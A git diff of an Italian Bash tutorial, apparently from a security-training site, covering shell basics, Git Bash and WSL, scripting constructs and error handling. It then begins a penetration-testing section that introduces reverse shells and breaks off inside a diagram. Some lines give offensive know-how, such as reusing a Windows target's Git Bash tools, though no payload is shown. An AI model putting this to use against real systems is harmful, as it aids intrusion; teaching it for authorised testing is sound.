@@ -1,10 +1,7 @@
 ---
-title: 'Bash: Guida Completa a Linux, Comandi e Scripting'
+title: "Bash: cos'è, comandi, script e uso nel pentest"
 slug: bash
-description: >-
-  Cos'è Bash e come funziona? Scopri comandi, variabili, pipe, permessi e
-  scripting Bash con una guida pratica da zero, pensata per Linux e
-  cybersecurity.
+description: "Bash spiegato da zero: cos'è, i comandi base, script con if, for e array. Poi reverse shell, errori che portano a root e come scrivere script più sicuri."
 image: /bash-linux-guida-completa.webp
 draft: false
 date: 2026-09-14T00:00:00.000Z
@@ -18,404 +15,514 @@ tags:
   - linux
   - terminale
   - sysadmin
+lastmod: 2027-01-01T00:00:00.000Z
 ---
+**Bash è la shell più diffusa su Linux: il programma che legge i comandi scritti nel terminale e li esegue.** Qui parti dai comandi base e arrivi a scrivere script veri. Poi il lato offensivo: reverse shell, script di root che si lasciano sfruttare e filtri da aggirare in laboratorio. Alla fine, come chiudere quelle porte.
 
-# Bash: Guida Completa a Comandi e Scripting Linux
+## Che cos'è Bash
 
-Bash è la shell che interpreta ed esegue i comandi digitati nel terminale su Linux e sistemi Unix-like. Permette di navigare nel filesystem, gestire file e processi, usare variabili, concatenare comandi e automatizzare attività attraverso script. È una delle competenze base per amministrazione di sistema, DevOps e sicurezza informatica.
+Bash è un programma che legge un comando, lo esegue e ti mostra il risultato. Il nome sta per **Bourne-Again Shell**. Programmi così si chiamano **shell**, e Bash è la più usata su Linux: la trovi già installata su Ubuntu, Debian, Kali e quasi ovunque.
 
-Questa guida ti porta da zero a un livello solido: sintassi, scripting, gestione degli errori, e perché chi fa ethical hacking non può farne a meno.
+È anche un linguaggio. I comandi che scrivi a mano puoi metterli in un file di testo, aggiungere condizioni e ripetizioni, e farli partire tutti insieme. Quel file è uno **script Bash**.
 
-**In questa guida**
+### Differenza tra terminale, shell e Bash
 
-1. Bash, shell e terminale: la differenza
-2. Bash vs sh, Zsh, Fish
-3. Il prompt
-4. Comandi base
-5. Variabili
-6. Quoting
-7. Redirezione, pipe e stdin/stdout/stderr
-8. Operatori di controllo: `&&`, `||`, `;`
-9. Permessi dei file
-10. Condizionali
-11. Cicli
-12. Funzioni
-13. Scrivere ed eseguire uno script
-14. Exit code e gestione degli errori
-15. `trap`
-16. Best practice per gli script Bash
-17. Bash e cybersecurity
-18. FAQ
-19. Come continuare a studiare
+Sono tre cose diverse che si aprono insieme, per questo si confondono:
 
-## Bash, shell e terminale: la differenza
+![Dal comando che scrivi al sistema che lo esegue](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgNTYwIDM3NyIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiBmb250LWZhbWlseT0iQXJpYWwsIEhlbHZldGljYSwgc2Fucy1zZXJpZiIgZGF0YS1zcGVjPSJbJnF1b3Q7ZmxvdyZxdW90OywgWyZxdW90O1Rlcm1pbmFsZSB8IExhIGZpbmVzdHJhIGRvdmUgc2NyaXZpIGUgbGVnZ2kmcXVvdDssICZxdW90O0Jhc2ggfCBMYSBzaGVsbDogY2FwaXNjZSBpbCBjb21hbmRvIGUgbG8gbGFuY2lhJnF1b3Q7LCAmcXVvdDtMaW51eCB8IElsIHNpc3RlbWEgY2hlIGVzZWd1ZSBpbCBwcm9ncmFtbWEmcXVvdDtdXSI+CiAgPGRlZnM+CiAgICA8bWFya2VyIGlkPSJhcnJvdyIgdmlld0JveD0iMCAwIDEwIDEwIiByZWZYPSI5IiByZWZZPSI1IiBtYXJrZXJXaWR0aD0iOCIgbWFya2VySGVpZ2h0PSI4IiBvcmllbnQ9ImF1dG8tc3RhcnQtcmV2ZXJzZSI+CiAgICAgIDxwYXRoIGQ9Ik0wLDAgTDEwLDUgTDAsMTAgeiIgZmlsbD0iI2ZmZmZmZiIvPgogICAgPC9tYXJrZXI+CiAgICA8bWFya2VyIGlkPSJhcnJvd1JlZCIgdmlld0JveD0iMCAwIDEwIDEwIiByZWZYPSI5IiByZWZZPSI1IiBtYXJrZXJXaWR0aD0iOCIgbWFya2VySGVpZ2h0PSI4IiBvcmllbnQ9ImF1dG8tc3RhcnQtcmV2ZXJzZSI+CiAgICAgIDxwYXRoIGQ9Ik0wLDAgTDEwLDUgTDAsMTAgeiIgZmlsbD0iI2ZmMDEwMyIvPgogICAgPC9tYXJrZXI+CiAgPC9kZWZzPgogIDxyZWN0IHdpZHRoPSI1NjAiIGhlaWdodD0iMzc3IiBmaWxsPSIjNmIwMDAxIi8+CiAgPHJlY3QgeD0iMjQiIHk9IjI0IiB3aWR0aD0iNTEyIiBoZWlnaHQ9IjgzIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIyODAiIHk9IjYyIiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjI0IiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIj4xLiBUZXJtaW5hbGU8L3RleHQ+CiAgPHRleHQgeD0iMjgwIiB5PSI4OCIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOSIgZm9udC13ZWlnaHQ9IjQwMCIgZmlsbD0iI2ZmZmZmZiI+TGEgZmluZXN0cmEgZG92ZSBzY3JpdmkgZSBsZWdnaTwvdGV4dD4KICA8bGluZSB4MT0iMjgwIiB5MT0iMTA3IiB4Mj0iMjgwIiB5Mj0iMTQ1IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSIyNCIgeT0iMTQ3IiB3aWR0aD0iNTEyIiBoZWlnaHQ9IjgzIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIyODAiIHk9IjE4NSIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIyNCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiI+Mi4gQmFzaDwvdGV4dD4KICA8dGV4dCB4PSIyODAiIHk9IjIxMSIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOSIgZm9udC13ZWlnaHQ9IjQwMCIgZmlsbD0iI2ZmZmZmZiI+TGEgc2hlbGw6IGNhcGlzY2UgaWwgY29tYW5kbyBlIGxvIGxhbmNpYTwvdGV4dD4KICA8bGluZSB4MT0iMjgwIiB5MT0iMjMwIiB4Mj0iMjgwIiB5Mj0iMjY4IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSIyNCIgeT0iMjcwIiB3aWR0aD0iNTEyIiBoZWlnaHQ9IjgzIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIyODAiIHk9IjMwOCIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIyNCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiI+My4gTGludXg8L3RleHQ+CiAgPHRleHQgeD0iMjgwIiB5PSIzMzQiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTkiIGZvbnQtd2VpZ2h0PSI0MDAiIGZpbGw9IiNmZmZmZmYiPklsIHNpc3RlbWEgY2hlIGVzZWd1ZSBpbCBwcm9ncmFtbWE8L3RleHQ+Cjwvc3ZnPgo=)
 
-Sono tre livelli distinti, e confonderli è l'errore più comune per chi inizia.
-
-```text
-Tu
- ↓
-Terminale (interfaccia)
- ↓
-Bash (shell/interprete)
- ↓
-Kernel Linux
- ↓
-Hardware
-```
-
-* **Terminale**: la finestra dove digiti. È solo l'interfaccia grafica (terminal emulator).
-* **Shell**: il programma che interpreta i comandi che scrivi. Bash è una shell tra le tante.
-* **Bash**: sta per Bourne Again SHell. Fa da intermediario tra te e il sistema operativo: tu scrivi testo, lei lo interpreta e la esegue chiamando il kernel.
-
-## Bash vs sh, Zsh, Fish
-
-Bash non è sinonimo di Linux, ed è una delle shell disponibili, non l'unica.
-
-| Shell | Caratteristica principale                                             |
-| ----- | --------------------------------------------------------------------- |
-| sh    | Shell Unix storica, base dello standard POSIX                         |
-| Bash  | Ampia compatibilità, diffusione e scripting maturo                    |
-| Zsh   | Interattività avanzata e personalizzazione (default su macOS moderno) |
-| Fish  | Sintassi moderna orientata alla facilità d'uso                        |
-
-Bash resta una delle shell più diffuse nell'ecosistema Linux ed è stata a lungo la scelta predefinita in molte distribuzioni, ma quale shell è attiva di default dipende dalla distribuzione e dalla configurazione del sistema — non va data per scontata.
-
-## Il prompt: come leggerlo
-
-Quando apri un terminale vedi qualcosa tipo:
+Il terminale è lo schermo, la shell è chi ti ascolta, Bash è una delle shell possibili. Per sapere quale stai usando:
 
 ```bash
-utente@hackita:~$
+# La shell assegnata al tuo utente
+echo $SHELL
+
+# La versione di Bash
+bash --version
 ```
 
-Si legge: `utente@nomehost:cartella-corrente$`. Il `$` finale indica un utente normale. Se vedi `#` al posto di `$`, sei root, l'amministratore con pieni poteri sul sistema.
+### Bash, sh e Zsh: che cosa cambia
 
-## Comandi base
+| Shell | Dove la trovi | Quando conta |
+| --- | --- | --- |
+| Bash | Quasi tutte le distribuzioni Linux | La scelta normale per gli script |
+| sh | Ovunque: su Ubuntu è un collegamento a `dash` | Script essenziali e sistemi ridotti |
+| Zsh | macOS e Kali Linux | Comoda da usare a mano, con più suggerimenti |
 
-Un comando Bash ha questa struttura:
+La differenza che ti blocca davvero è tra Bash e `sh`. Gli array, le doppie quadre `[[ ]]` e le connessioni con `/dev/tcp` in `dash` non esistono. Se un comando copiato da una guida fallisce senza motivo, spesso lo sta leggendo `sh`: scrivi `bash` e riprova.
+
+Oh My Bash e Oh My Zsh non sono altre shell. Sono raccolte di temi e scorciatoie che si aggiungono a quella che hai.
+
+### Git Bash e Bash su Windows
+
+Su Windows hai due strade, e servono a cose diverse.
+
+- **Git Bash** arriva con Git for Windows. È un'emulazione: hai Git e i comandi più comuni, ma lavori sempre su Windows. Va bene per i repository e per piccoli script.
+- **WSL** installa un Linux vero dentro Windows, di partenza Ubuntu. È la scelta giusta per imparare Bash e per gli strumenti di sicurezza.
+
+Per WSL apri PowerShell come amministratore, lancia questo comando e riavvia:
+
+```powershell
+wsl --install
+```
+
+### Git Bash download e primi passi
+
+Scarica Git for Windows da `gitforwindows.org`, oppure installalo da PowerShell:
+
+```powershell
+winget install --id Git.Git -e --source winget
+```
+
+Poi apri **Git Bash** dal menu Start, oppure con il tasto destro su una cartella. All'inizio confondono due cose: i dischi si scrivono in un altro modo, quindi `C:\Users` diventa `/c/Users`, e per incollare si usa Shift+Ins, non Ctrl+V.
 
 ```bash
-comando [opzioni] [argomenti]
+cd /c/Users
+ls -la
+git --version
 ```
 
-Esempio:
+In un test su una macchina Windows cerca questa installazione: porta con sé `bash`, `ssh` e `curl`, programmi veri che l'azienda ha già approvato.
+
+## I comandi Bash da sapere per primi
+
+Con questi ti muovi nel sistema, leggi i file e cerchi quello che ti serve:
+
+| Comando | Che cosa fa |
+| --- | --- |
+| `pwd` | Dice in quale cartella sei |
+| `ls -la` | Elenca i file, anche quelli nascosti, con i permessi |
+| `cd /etc` | Entra in una cartella |
+| `cat file.txt` | Mostra un file |
+| `cp`, `mv`, `rm` | Copia, sposta, cancella |
+| `grep testo file.txt` | Cerca un testo in un file |
+| `chmod +x script.sh` | Rende eseguibile un file |
+| `man bash` | Apre il manuale di Bash |
+
+`rm` non ha un cestino: quello che cancelli è perso. Per la raccolta completa c'è la lista dei [100 comandi Linux più usati](/articoli/top-100-comandi-linux/).
+
+### Pipe e redirezioni: unire i comandi
+
+La **pipe** (`|`) passa il risultato di un comando a quello dopo. La **redirezione** (`>`) lo manda in un file. Tre canali hanno un numero: 0 è quello che entra, 1 il risultato, 2 gli errori.
 
 ```bash
-ls -la /home
-```
-
-* `ls` è il comando (lista file e cartelle)
-* `-la` sono le opzioni (mostra tutto, formato lungo)
-* `/home` è l'argomento (dove guardare)
-
-Comandi che userai ogni giorno:
-
-```bash
-pwd              # mostra la cartella in cui ti trovi
-cd cartella      # entra in una cartella
-ls               # elenca file e cartelle
-cat file.txt     # mostra il contenuto di un file
-mkdir nuova      # crea una cartella
-rm file.txt      # elimina un file
-cp a.txt b.txt   # copia
-mv a.txt b.txt   # sposta/rinomina
-```
-
-Bash non insegna da sola i comandi: li interpreta. Una volta capita la logica delle pipe e della composizione, sequenze come questa diventano naturali:
-
-```bash
-grep "error" logfile.txt | sort | uniq -c
-find /var/log -type f -name "*.log"
-```
-
-Il modello mentale Unix è sempre lo stesso: tanti piccoli strumenti, combinati con `|`, per ottenere un risultato complesso. Per l'elenco completo dei comandi più usati vedi [top 100 comandi Linux](/articoli/top-100-comandi-linux/).
-
-## Variabili
-
-Si assegnano senza spazi intorno al segno `=`:
-
-```bash
-nome="Hackita"
-echo $nome
-```
-
-Il `$` davanti al nome serve per **leggere** il valore. Senza `$` stai solo nominando la variabile.
-
-Bash ha anche variabili d'ambiente già pronte:
-
-```bash
-echo $HOME    # la tua cartella home
-echo $PATH    # dove Bash cerca gli eseguibili
-echo $USER    # il tuo nome utente
-```
-
-`$PATH` è la lista di cartelle in cui Bash cerca un binario quando digiti un comando. Se scrivi `nmap` e funziona, è perché l'eseguibile si trova in una delle cartelle elencate in `$PATH`.
-
-## Quoting: virgolette singole, doppie e niente
-
-Punto su cui quasi tutti inciampano all'inizio.
-
-```bash
-nome="Hackita"
-echo "Ciao $nome"     # Ciao Hackita -> la variabile viene espansa
-echo 'Ciao $nome'     # Ciao $nome -> testo letterale, niente espansione
-echo Ciao $nome       # funziona ma è rischioso con spazi/caratteri speciali
-```
-
-Regola pratica: usa sempre `"$variabile"` con le doppie virgolette, specialmente con percorsi o input esterno. Lasciare una variabile senza quoting è una delle cause più comuni di script che si rompono su spazi o caratteri speciali — o che, nel peggiore dei casi, eseguono un comando diverso da quello previsto.
-
-## Redirezione, pipe e stdin/stdout/stderr
-
-Ogni processo Bash ha tre canali di comunicazione, identificati da un numero:
-
-```text
-stdin  → 0  (input)
-stdout → 1  (output normale)
-stderr → 2  (output di errore)
-```
-
-Comandi di redirezione:
-
-```bash
-ls > lista.txt        # salva stdout in un file (sovrascrive)
-ls >> lista.txt        # aggiunge stdout alla fine del file
-cat < lista.txt         # legge il file come input (stdin)
-comando1 | comando2     # passa stdout di comando1 come stdin a comando2
-```
-
-Puoi anche gestire i canali separatamente:
-
-```bash
-comando > output.txt          # solo stdout nel file
-comando 2> errori.txt          # solo stderr nel file
-comando > output.txt 2>&1      # sia stdout che stderr nello stesso file
-comando 2>/dev/null             # scarta gli errori
-```
-
-Esempio pratico:
-
-```bash
+# Solo le righe che contengono bash
 cat /etc/passwd | grep bash
+
+# Salva il risultato (sovrascrive il file)
+ls > list.txt
+
+# Aggiunge in fondo, senza cancellare
+ls >> list.txt
+
+# Risultato ed errori nello stesso file
+ls /etc /missing > all.txt 2>&1
+
+# Butta via gli errori
+find / -name "*.conf" 2>/dev/null
 ```
 
-Si legge: "mostrami il contenuto di /etc/passwd, poi filtra solo le righe che contengono 'bash'".
+Per concatenare: `&&` esegue il secondo comando solo se il primo riesce, `||` solo se fallisce, `;` in ogni caso.
 
-## Operatori di controllo: `&&`, `||`, `;`
+## Bash scripting: scrivi il primo script
 
-Servono a concatenare comandi in base al loro esito:
+Crea un file `hello.sh` con dentro questo:
 
 ```bash
-comando1 && comando2   # esegue comando2 solo se comando1 ha successo
-comando1 || comando2   # esegue comando2 solo se comando1 fallisce
-comando1 ; comando2    # esegue entrambi, indipendentemente dal risultato del primo
+#!/bin/bash
+# Saluta la persona indicata
+name="$1"
+echo "Hello $name"
 ```
 
-Questi operatori si collegano direttamente al concetto di exit code, spiegato più avanti.
-
-## Permessi dei file
-
-Ogni file in Linux ha permessi di lettura (r), scrittura (w) ed esecuzione (x), assegnati a proprietario, gruppo e altri utenti.
+La prima riga si chiama **shebang** e dice con quale programma leggere il file: `/bin/bash` è il percorso di Bash. Le righe che iniziano con `#` sono commenti. `$1` è la prima parola che scrivi dopo il nome dello script. Rendilo eseguibile e lancialo:
 
 ```bash
-ls -l file.sh
--rwxr-xr-- 1 utente utente 220 set 13 10:00 file.sh
+chmod +x hello.sh
+./hello.sh Marta
 ```
-
-Si legge: proprietario può leggere/scrivere/eseguire, gruppo può leggere/eseguire, altri solo leggere.
-
-Per modificarli:
-
-```bash
-chmod +x script.sh            # rendi eseguibile
-chmod 750 script.sh            # permessi numerici precisi
-chown utente:gruppo file.sh    # cambia proprietario
-```
-
-I permessi non sono un dettaglio burocratico: una configurazione troppo permissiva su uno script eseguito da root è una delle porte d'ingresso più comuni per l'escalation di privilegi. Guida completa: [privilege escalation Linux](/articoli/linux-privesc/).
-
-## Condizionali
-
-```bash
-if [[ -f "$file" ]]; then
-    echo "Il file esiste"
-else
-    echo "Il file non esiste"
-fi
-```
-
-Test comuni: `-f` (è un file), `-d` (è una cartella), `-x` (è eseguibile), `-z` (stringa vuota), `-eq`/`-ne` (uguale/diverso tra numeri).
-
-Nota su `[[ ]]` vs `[ ]`: `[ ]` è il test POSIX classico, `[[ ]]` è un'estensione di Bash con sintassi più robusta (niente problemi di quoting con variabili vuote, supporto a `&&`/`||` interni). Negli script Bash, preferisci `[[ ]]`.
-
-## Cicli
-
-```bash
-for i in 1 2 3; do
-    echo "Numero: $i"
-done
-```
-
-```bash
-while [[ $contatore -lt 5 ]]; do
-    echo $contatore
-    contatore=$((contatore + 1))
-done
-```
-
-## Funzioni
-
-```bash
-saluta() {
-    local nome="$1"
-    echo "Ciao $nome"
-}
-
-saluta "Hackita"
-```
-
-`$1` è il primo argomento passato alla funzione, `$2`/`$3` seguono la stessa logica, `$@` rappresenta tutti gli argomenti insieme. `local` limita la variabile allo scope della funzione, evitando che sporchi l'ambiente globale dello script.
-
-## Scrivere ed eseguire uno script
-
-Uno script è un file di testo, tipicamente con estensione `.sh`, che contiene una sequenza di comandi.
-
-```bash
-#!/usr/bin/env bash
-# Questo script stampa la data e i file nella cartella corrente
-
-echo "Oggi è: $(date)"
-ls
-```
-
-La prima riga (`#!/usr/bin/env bash`) è lo **shebang**: dice al sistema quale interprete usare per eseguire il file.
-
-Per lanciarlo:
-
-```bash
-chmod +x mioscript.sh
-./mioscript.sh
-```
-
-## Exit code e gestione degli errori
-
-Ogni processo, quando termina, restituisce uno status di uscita: convenzionalmente `0` indica successo, un valore diverso da `0` indica una condizione di errore o comunque un esito non riuscito secondo il programma.
-
-```bash
-ls /cartella/inesistente
-echo $?
-```
-
-`$?` mostra l'exit code dell'ultimo comando eseguito. È utile non solo per debug, ma per far reagire lo script a un fallimento:
-
-```bash
-if ! cp "$origine" "$destinazione"; then
-    echo "Errore durante la copia" >&2
-    exit 1
-fi
-```
-
-Molto più utile del semplice controllo manuale di `$?` dopo ogni comando.
-
-## `trap`
-
-`trap` esegue un'azione quando lo script riceve un segnale o termina, utile per pulire file temporanei o gestire un'interruzione forzata (es. Ctrl+C):
-
-```bash
-cleanup() {
-    rm -f "$tmpfile"
-}
-
-trap cleanup EXIT
-```
-
-## Best practice per gli script Bash
-
-Qualche accorgimento che alza parecchio l'affidabilità di uno script:
-
-```bash
-#!/usr/bin/env bash
-set -euo pipefail
-```
-
-* `set -e`: interrompe lo script al primo comando che fallisce
-* `set -u`: interrompe lo script se usi una variabile non definita
-* `set -o pipefail`: fa fallire una pipe se fallisce un qualsiasi comando al suo interno, non solo l'ultimo
-
-Altri accorgimenti:
-
-```bash
-readonly COSTANTE="valore"   # variabile non modificabile
-local variabile              # variabile locale a una funzione
-
-if [[ $# -lt 1 ]]; then
-    echo "Uso: $0 <file>"
-    exit 1
-fi
-```
-
-E, come già detto: quota sempre le variabili con `"$variabile"`.
-
-Prima di considerare uno script pronto, vale la pena passarlo attraverso [ShellCheck](https://www.shellcheck.net/), un analizzatore statico che individua automaticamente errori di quoting, variabili non usate e altre insidie comuni negli script Bash.
-
-## Bash e cybersecurity
-
-Bash non è solo comodità per sysadmin. In un contesto offensivo — sempre su lab autorizzati come HackTheBox o ambienti di test per cui si ha un'autorizzazione esplicita — Bash entra in gioco in diversi momenti:
-
-**Automazione dell'enumerazione.** Script Bash per lanciare in sequenza scansioni, raccogliere output e filtrarlo automaticamente, invece di ripetere comandi a mano.
-
-**Analisi di file e log.** Pipe con `grep`, `sort`, `uniq`, `awk` per estrarre informazioni utili da log e file di configurazione durante un'analisi post-exploitation.
-
-**Gestione di processi e permessi.** Capire permessi e proprietà dei file è alla base della ricerca di vettori di privilege escalation.
-
-**LOLBins e binari con permessi elevati.** Molti binari che invocano una shell al loro interno, se eseguiti con privilegi elevati (es. via sudo o SUID), permettono di ottenere una shell privilegiata. Esempi concreti su [GTFOBins](https://gtfobins.org/).
-
-**Cron job mal configurati.** Script Bash lanciati da root via cron, con variabili non quotate o path relativi, sono una fonte concreta di vulnerabilità reali. Approfondimento su [crontab](/articoli/crontab/).
-
-**Reverse shell.** Diverse reverse shell one-liner sfruttano la redirezione dei file descriptor di Bash per aprire una connessione verso una macchina attaccante.
-
-Le tecniche di command execution e reverse shell vanno utilizzate esclusivamente su sistemi propri o su ambienti per i quali si dispone di un'autorizzazione esplicita.
-
-## FAQ su Bash
-
-**Bash è un linguaggio di programmazione?**
-Bash è principalmente una shell, ma include funzionalità — variabili, condizioni, cicli, funzioni, gestione degli errori — che permettono di scrivere veri e propri script.
-
-**Bash è uguale al terminale?**
-No. Il terminale è l'interfaccia attraverso cui interagisci con una shell. Bash è una delle shell che puoi eseguire all'interno del terminale.
-
-**Bash funziona solo su Linux?**
-No. È disponibile su diversi sistemi Unix-like e può essere usata anche su macOS e, tramite ambienti dedicati, su Windows.
-
-**A cosa serve Bash?**
-A eseguire comandi, amministrare sistemi, manipolare file, automatizzare attività e scrivere script.
-
-**Bash è difficile da imparare?**
-I comandi fondamentali sono relativamente semplici. La parte più complessa arriva con quoting, redirezione, gestione dei processi ed errori, e scripting avanzato.
-
-**Bash serve per l'ethical hacking?**
-Sì, soprattutto per automazione, enumerazione e scripting durante attività di sicurezza autorizzate.
-
-## Come continuare a studiare
 
 ```text
-Terminale
-   ↓
-File e directory
-   ↓
-Pipe e redirezione
-   ↓
-Variabili e quoting
-   ↓
-Condizioni e cicli
-   ↓
-Funzioni
-   ↓
-Exit code e gestione errori
-   ↓
-Scripting avanzato
-   ↓
-Bash e sicurezza
+Hello Marta
 ```
 
-Da qui, i passi naturali sono approfondire i [100 comandi Linux più usati](/articoli/top-100-comandi-linux/), capire come [privilege escalation Linux](/articoli/linux-privesc/) sfrutta spesso proprio script e permessi mal configurati, e studiare [GTFOBins](/articoli/gtfobins/) e [crontab](/articoli/crontab/) per vedere Bash applicata concretamente in un contesto offensivo.
+Il `./` serve perché Bash cerca i programmi solo nelle cartelle elencate nella variabile `PATH`, e la cartella dove ti trovi di solito non c'è.
+
+### Variabili, virgolette e input
+
+Una variabile si crea senza spazi intorno all'uguale e si legge con il dollaro. Le virgolette decidono come:
+
+```bash
+name="Hackita"
+
+# Stampa: Hello Hackita
+echo "Hello $name"
+
+# Stampa: Hello $name
+echo 'Hello $name'
+
+# Il risultato di un comando dentro una variabile
+today=$(date +%F)
+
+# Chiede un valore a chi usa lo script
+read -rp "Address: " ip
+```
+
+Abituati a scrivere sempre `"$name"`, con le doppie. Senza, un nome con uno spazio diventa due nomi. Nella nostra prova `ls` su `report finale.txt` ha cercato due file diversi e non ne ha trovato nessuno. Più avanti vedrai che lo stesso errore può aprire una porta a un attaccante.
+
+### Array in Bash
+
+Un array è una lista dentro una sola variabile. Si conta da zero:
+
+```bash
+hosts=(web01 web02 db01)
+
+# Il primo elemento: web01
+echo "${hosts[0]}"
+
+# Quanti sono: 3
+echo "${#hosts[@]}"
+
+for host in "${hosts[@]}"; do
+  echo "$host"
+done
+```
+
+### If, elif, else
+
+Lo spazio dopo `[[` e prima di `]]` è obbligatorio. È la prima cosa da controllare quando un `if` non va.
+
+```bash
+file="$1"
+
+if [[ -f "$file" ]]; then
+  echo "It is a file"
+elif [[ -d "$file" ]]; then
+  echo "It is a folder"
+else
+  echo "Not found"
+fi
+```
+
+| Condizione | Vera quando |
+| --- | --- |
+| `-f` | Il file esiste ed è un file normale |
+| `-d` | Esiste ed è una cartella |
+| `-z` | Il testo è vuoto |
+| `==` e `!=` | I testi sono uguali o diversi |
+| `-eq`, `-gt`, `-lt` | Numeri: uguale, maggiore, minore |
+
+### Ciclo for, while e until
+
+Il `for` ripete per ogni elemento, il `while` finché una condizione è vera, `until` finché diventa vera:
+
+```bash
+# Dieci giri
+for i in {1..10}; do
+  echo "$i"
+done
+
+# Ogni file di testo della cartella
+for f in *.txt; do
+  echo "$f"
+done
+
+# Un file letto riga per riga
+while IFS= read -r host; do
+  echo "$host"
+done < hosts.txt
+
+# Fino a zero
+n=3
+until [[ $n -eq 0 ]]; do
+  n=$((n-1))
+done
+```
+
+Non scrivere `for f in $(ls *.txt)`: un file con uno spazio nel nome viene spezzato in due. `*.txt` da solo fa la cosa giusta.
+
+### Funzioni
+
+Una funzione dà un nome a un gruppo di comandi. Dentro, `$1` è il primo valore che le passi, e `local` tiene la variabile lì dentro:
+
+```bash
+greet() {
+  local name="$1"
+  echo "Hello $name"
+}
+
+greet Marta
+```
+
+### Fermarsi agli errori: set, trap ed exit code
+
+Ogni comando finisce con un numero, l'**exit code**: 0 vuol dire riuscito, tutto il resto è un problema. Lo leggi con `echo $?`. Di suo Bash prosegue anche dopo un errore. Queste righe in cima allo script lo rendono prudente:
+
+```bash
+#!/bin/bash
+set -euo pipefail
+
+tmp=$(mktemp)
+trap 'rm -f "$tmp"' EXIT
+```
+
+- `-e` si ferma al primo comando che fallisce, salvo eccezioni come i comandi dentro un `if`.
+- `-u` si ferma se usi una variabile che non esiste.
+- `pipefail` si accorge degli errori in mezzo a una pipe: senza, `false | true` risulta riuscito.
+- `trap ... EXIT` cancella il file temporaneo comunque vada a finire.
+
+Prima di usare uno script, passalo a **ShellCheck** con `shellcheck script.sh`: trova da solo le virgolette mancanti. Per vedere ogni riga mentre viene eseguita usa `bash -x script.sh`.
+
+## Bash nel penetration test
+
+Su un server Linux violato Bash c'è quasi sempre, e non fa scattare allarmi per il solo fatto di esistere. Per questo è il primo strumento di chi attacca: MITRE lo cataloga come tecnica T1059.004. I comandi che seguono sono per laboratori, CTF e test autorizzati per iscritto.
+
+### Reverse shell con Bash
+
+In una **reverse shell** è la macchina colpita a collegarsi alla tua. Funziona spesso perché i firewall controllano chi entra più di chi esce.
+
+![Reverse shell: è la vittima che apre la connessione](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgNTYwIDM0MyIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiBmb250LWZhbWlseT0iQXJpYWwsIEhlbHZldGljYSwgc2Fucy1zZXJpZiIgZGF0YS1zcGVjPSJbJnF1b3Q7c2VxdWVuY2UmcXVvdDssIFsmcXVvdDtBdHRhY2NhbnRlIHwgU2VydmVyIGNvbHBpdG8mcXVvdDssICZxdW90OyEgMiAmZ3Q7IDEgfCBBcHJlIHVuYSBjb25uZXNzaW9uZSB2ZXJzbyBsJiN4Mjc7YXR0YWNjYW50ZSZxdW90OywgJnF1b3Q7MSAmZ3Q7IDIgfCBNYW5kYSB1biBjb21hbmRvLCBwZXIgZXNlbXBpbyBpZCZxdW90OywgJnF1b3Q7MiAmZ3Q7IDEgfCBSZXN0aXR1aXNjZSBpbCByaXN1bHRhdG8mcXVvdDtdXSI+CiAgPGRlZnM+CiAgICA8bWFya2VyIGlkPSJhcnJvdyIgdmlld0JveD0iMCAwIDEwIDEwIiByZWZYPSI5IiByZWZZPSI1IiBtYXJrZXJXaWR0aD0iOCIgbWFya2VySGVpZ2h0PSI4IiBvcmllbnQ9ImF1dG8tc3RhcnQtcmV2ZXJzZSI+CiAgICAgIDxwYXRoIGQ9Ik0wLDAgTDEwLDUgTDAsMTAgeiIgZmlsbD0iI2ZmZmZmZiIvPgogICAgPC9tYXJrZXI+CiAgICA8bWFya2VyIGlkPSJhcnJvd1JlZCIgdmlld0JveD0iMCAwIDEwIDEwIiByZWZYPSI5IiByZWZZPSI1IiBtYXJrZXJXaWR0aD0iOCIgbWFya2VySGVpZ2h0PSI4IiBvcmllbnQ9ImF1dG8tc3RhcnQtcmV2ZXJzZSI+CiAgICAgIDxwYXRoIGQ9Ik0wLDAgTDEwLDUgTDAsMTAgeiIgZmlsbD0iI2ZmMDEwMyIvPgogICAgPC9tYXJrZXI+CiAgPC9kZWZzPgogIDxyZWN0IHdpZHRoPSI1NjAiIGhlaWdodD0iMzQzIiBmaWxsPSIjNmIwMDAxIi8+CiAgPGxpbmUgeDE9IjE0NiIgeTE9Ijc1IiB4Mj0iMTQ2IiB5Mj0iMzMxIiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMSIgc3Ryb2tlLWRhc2hhcnJheT0iNiw0Ii8+CiAgPGxpbmUgeDE9IjQxNCIgeTE9Ijc1IiB4Mj0iNDE0IiB5Mj0iMzMxIiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMSIgc3Ryb2tlLWRhc2hhcnJheT0iNiw0Ii8+CiAgPHJlY3QgeD0iMTI1LjA5MSIgeT0i